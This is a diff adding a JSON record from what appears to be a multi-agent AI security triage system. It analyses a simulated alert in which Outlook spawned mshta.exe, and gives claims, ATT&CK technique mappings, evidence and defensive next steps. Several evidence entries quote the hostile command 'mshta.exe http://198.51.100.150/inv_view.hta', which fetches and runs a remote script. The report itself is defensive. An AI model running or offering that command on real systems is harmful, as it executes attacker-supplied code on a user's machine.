@@ -1,0 +1,385 @@
+{
+ "alert_id": "HOLD-01",
+ "model": "gemini-3.5-flash-lite",
+ "error": null,
+ "severity_policy": "v1",
+ "severity_ceiling": null,
+ "policy_clamped": false,
+ "report": {
+  "alert_id": "HOLD-01",
+  "severity": "high",
+  "summary": "An Office application, OUTLOOK.EXE, spawned mshta.exe on host WS-PRC-07 to execute a remote HTA script from an external IP address (198.51.100.150).",
+  "claims": [
+   {
+    "text": "Alert reported by EDR on host WS-PRC-07 that Outlook launched mshta with a remote URL.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "OUTLOOK.EXE (pid 3200) started by explorer.exe spawned mshta.exe (pid 3260) under user CORP\\swong on host WS-PRC-07.",
+    "evidence_ids": [
+     "LN-6",
+     "LN-7"
+    ]
+   },
+   {
+    "text": "mshta.exe executed with command line 'mshta.exe http://198.51.100.150/inv_view.hta'.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-3",
+     "LN-7"
+    ]
+   },
+   {
+    "text": "mshta.exe established two outbound HTTP connections to external destination 198.51.100.150:80.",
+    "evidence_ids": [
+     "LN-4",
+     "LN-7"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1218.005",
+    "name": "Mshta",
+    "tactic": "stealth",
+    "evidence_ids": [
+     "LN-2",
+     "LN-3",
+     "LN-7",
+     "TI-1"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1059",
+    "name": "Command and Scripting Interpreter",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-2",
+     "LN-3",
+     "TI-2"
+    ],
+    "confidence": "medium"
+   },
+   {
+    "technique_id": "T1204.002",
+    "name": "Malicious File",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-6",
+     "LN-7",
+     "TI-3"
+    ],
+    "confidence": "medium"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-PRC-07 from the network to prevent further outbound communication.",
+   "Collect process memory and disk artifacts from host WS-PRC-07 for forensic analysis.",
+   "Review mailboxes and email gateway logs for user CORP\\swong to identify the delivery mechanism of the HTA launcher.",
+   "Block external IP address 198.51.100.150 at the network firewall or proxy.",
+   "Tune detection rules to alert on Office applications spawning script interpreters like mshta.exe."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-PRC-07: 'Outlook launched mshta with a remote URL'. Description: 'mshta.exe started as a child of OUTLOOK.EXE.'",
+    "tags": []
+   },
+   {
+    "id": "LN-6",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 3200 C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE started by C:\\Windows\\explorer.exe (pid 2000) as user CORP\\swong; command line 'OUTLOOK.EXE'; 0 connections",
+    "tags": []
+   },
+   {
+    "id": "LN-7",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 3260 C:\\Windows\\System32\\mshta.exe started by C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE (pid 3200) as user CORP\\swong; command line 'mshta.exe http://198.51.100.150/inv_view.hta'; 2 connections to 198.51.100.150:80",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 3260 mshta.exe, parent outlook.exe (pid 3200): an Office application started a shell or script host (typical of malicious macros); command line 'mshta.exe http://198.51.100.150/inv_view.hta'",
+    "tags": [
+     "malicious_document"
+    ]
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 3260 mshta.exe: mshta running remote or inline script; command line 'mshta.exe http://198.51.100.150/inv_view.hta'",
+    "tags": [
+     "lolbin_execution"
+    ]
+   },
+   {
+    "id": "LN-4",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "2 connections to 1 external destination(s): 198.51.100.150:80 (no domain) x2 from pid [3260]",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1218.005 'Mshta' (tactics: stealth)",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1059 'Command and Scripting Interpreter' (tactics: execution)",
+    "tags": []
+   },
+   {
+    "id": "TI-3",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1204.002 'Malicious File' (tactics: execution)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "report_without_critic": {
+  "alert_id": "HOLD-01",
+  "severity": "high",
+  "summary": "An Office application, OUTLOOK.EXE, spawned mshta.exe on host WS-PRC-07 to execute a remote HTA script from an external IP address (198.51.100.150).",
+  "claims": [
+   {
+    "text": "Alert reported by EDR on host WS-PRC-07 that Outlook launched mshta with a remote URL.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "OUTLOOK.EXE (pid 3200) started by explorer.exe spawned mshta.exe (pid 3260) under user CORP\\swong on host WS-PRC-07.",
+    "evidence_ids": [
+     "LN-6",
+     "LN-7"
+    ]
+   },
+   {
+    "text": "mshta.exe executed with command line 'mshta.exe http://198.51.100.150/inv_view.hta'.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-3",
+     "LN-7"
+    ]
+   },
+   {
+    "text": "mshta.exe established two outbound HTTP connections to external destination 198.51.100.150:80.",
+    "evidence_ids": [
+     "LN-4",
+     "LN-7"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1218.005",
+    "name": "Mshta",
+    "tactic": "stealth",
+    "evidence_ids": [
+     "LN-2",
+     "LN-3",
+     "LN-7",
+     "TI-1"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1059",
+    "name": "Command and Scripting Interpreter",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-2",
+     "LN-3",
+     "TI-2"
+    ],
+    "confidence": "medium"
+   },
+   {
+    "technique_id": "T1204.002",
+    "name": "Malicious File",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-6",
+     "LN-7",
+     "TI-3"
+    ],
+    "confidence": "medium"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-PRC-07 from the network to prevent further outbound communication.",
+   "Collect process memory and disk artifacts from host WS-PRC-07 for forensic analysis.",
+   "Review mailboxes and email gateway logs for user CORP\\swong to identify the delivery mechanism of the HTA launcher.",
+   "Block external IP address 198.51.100.150 at the network firewall or proxy.",
+   "Tune detection rules to alert on Office applications spawning script interpreters like mshta.exe."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-PRC-07: 'Outlook launched mshta with a remote URL'. Description: 'mshta.exe started as a child of OUTLOOK.EXE.'",
+    "tags": []
+   },
+   {
+    "id": "LN-6",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 3200 C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE started by C:\\Windows\\explorer.exe (pid 2000) as user CORP\\swong; command line 'OUTLOOK.EXE'; 0 connections",
+    "tags": []
+   },
+   {
+    "id": "LN-7",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 3260 C:\\Windows\\System32\\mshta.exe started by C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE (pid 3200) as user CORP\\swong; command line 'mshta.exe http://198.51.100.150/inv_view.hta'; 2 connections to 198.51.100.150:80",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 3260 mshta.exe, parent outlook.exe (pid 3200): an Office application started a shell or script host (typical of malicious macros); command line 'mshta.exe http://198.51.100.150/inv_view.hta'",
+    "tags": [
+     "malicious_document"
+    ]
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 3260 mshta.exe: mshta running remote or inline script; command line 'mshta.exe http://198.51.100.150/inv_view.hta'",
+    "tags": [
+     "lolbin_execution"
+    ]
+   },
+   {
+    "id": "LN-4",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "2 connections to 1 external destination(s): 198.51.100.150:80 (no domain) x2 from pid [3260]",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1218.005 'Mshta' (tactics: stealth)",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1059 'Command and Scripting Interpreter' (tactics: execution)",
+    "tags": []
+   },
+   {
+    "id": "TI-3",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1204.002 'Malicious File' (tactics: execution)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "check_issues_v0": [],
+ "final_issues": [],
+ "review_log": [
+  {
+   "round": 0,
+   "critic_verdict": "approve",
+   "critic_issues": 0,
+   "check_issues": 0
+  }
+ ],
+ "delegations": [
+  {
+   "agent": "log_network_analyst",
+   "called": true,
+   "brief": "Investigate process tree where OUTLOOK.EXE spawned mshta.exe. Check full command lines, parent-child relationships, and network connections made by mshta.exe or OUTLOOK.EXE."
+  },
+  {
+   "agent": "static_analyst",
+   "called": false,
+   "brief": "Skip static analysis as no file is present."
+  },
+  {
+   "agent": "threat_intel_analyst",
+   "called": true,
+   "brief": "Map the findings from log_network_analyst to MITRE ATT&CK techniques and check past alert history."
+  }
+ ],
+ "ledger_ids": [
+  "AL-1",
+  "LN-1",
+  "LN-2",
+  "LN-3",
+  "LN-4",
+  "LN-5",
+  "LN-6",
+  "LN-7",
+  "TI-1",
+  "TI-2",
+  "TI-3"
+ ],
+ "totals": {
+  "model_calls": 11,
+  "api_calls": 11,
+  "cached_calls": 0,
+  "tool_calls": 22,
+  "input_tokens": 30262,
+  "output_tokens": 3187,
+  "thinking_tokens": 0,
+  "total_tokens": 33449,
+  "estimated_cost_usd": 0.017046099999999998,
+  "wall_time_s": 19.282,
+  "rate_limit_wait_s": 0,
+  "errors": 0,
+  "agents": [
+   "intake",
+   "supervisor",
+   "log_network_analyst",
+   "threat_intel_analyst",
+   "check_findings",
+   "report_writer",
+   "check_report",
+   "critic",
+   "route_after_critic",
+   "finalize"
+  ]
+ },
+ "cost": {
+  "reflection_calls": 1,
+  "reflection_tokens": 1905,
+  "calls_by_agent": {
+   "supervisor": 3,
+   "log_network_analyst": 3,
+   "threat_intel_analyst": 3,
+   "report_writer": 1,
+   "critic": 1
+  }
+ }
+}
